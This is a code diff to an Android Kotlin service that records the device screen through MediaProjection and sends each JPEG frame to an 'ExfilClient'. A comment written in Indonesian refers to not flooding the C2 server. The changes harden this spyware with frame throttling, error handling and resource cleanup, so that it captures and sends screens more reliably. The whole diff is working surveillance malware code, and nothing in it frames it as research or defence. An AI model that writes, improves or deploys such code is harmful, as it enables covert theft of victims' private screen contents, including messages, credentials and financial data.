@@ -19,23 +19,38 @@ import android.os.Looper
 import android.util.DisplayMetrics
 import android.view.WindowManager
 import java.io.ByteArrayOutputStream
+import java.util.concurrent.atomic.AtomicBoolean
 
 class ScreenCaptureService : Service() {
     private var projection: MediaProjection? = null
     private var imageReader: ImageReader? = null
     private var virtualDisplay: android.hardware.display.VirtualDisplay? = null
     private val handler = Handler(Looper.getMainLooper())
+    private val stopped = AtomicBoolean(false)
+    private var lastFrameTime = 0L
+    private val minFrameInterval = 1000L // 1 FPS untuk menghindari OOM & banjir C2
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         startForeground(1, buildNotification())
 
         val resultCode = intent?.getIntExtra("code", 0) ?: 0
         val data: Intent? = intent?.getParcelableExtra("data")
+        if (data == null) {
+            stopSelf()
+            return START_NOT_STICKY
+        }
+
         val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        projection = mpm.getMediaProjection(resultCode, data!!)
+        try {
+            projection = mpm.getMediaProjection(resultCode, data)
+        } catch (e: Exception) {
+            stopSelf()
+            return START_NOT_STICKY
+        }
 
         projection?.registerCallback(object : MediaProjection.Callback() {
             override fun onStop() {
+                stopped.set(true)
                 stopSelf()
             }
         }, handler)
@@ -87,7 +102,15 @@ class ScreenCaptureService : Service() {
         )
 
         imageReader!!.setOnImageAvailableListener({ reader ->
-            val image = reader.acquireLatestImage() ?: return@setOnImageAvailableListener
+            if (stopped.get()) return@setOnImageAvailableListener
+            val now = System.currentTimeMillis()
+            if (now - lastFrameTime < minFrameInterval) {
+                // skip frame untuk throttle
+                try { reader.acquireLatestImage()?.close() } catch (_: Exception) {}
+                return@setOnImageAvailableListener
+            }
+            lastFrameTime = now
+            val image = try { reader.acquireLatestImage() } catch (e: Exception) { null } ?: return@setOnImageAvailableListener
             try {
                 val plane = image.planes[0]
                 val buffer = plane.buffer
@@ -106,6 +129,9 @@ class ScreenCaptureService : Service() {
                 val baos = ByteArrayOutputStream()
                 cropped.compress(Bitmap.CompressFormat.JPEG, 40, baos)
                 ExfilClient.sendFrame(baos.toByteArray())
+
+                bitmap.recycle()
+                cropped.recycle()
             } catch (e: Exception) {
                 // abaikan frame rusak
             } finally {
@@ -115,10 +141,12 @@ class ScreenCaptureService : Service() {
     }
 
     override fun onDestroy() {
+        stopped.set(true)
+        handler.removeCallbacksAndMessages(null)
+        try { virtualDisplay?.release() } catch (_: Exception) {}
+        try { imageReader?.close() } catch (_: Exception) {}
+        try { projection?.stop() } catch (_: Exception) {}
         super.onDestroy()
-        virtualDisplay?.release()
-        imageReader?.close()
-        projection?.stop()
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
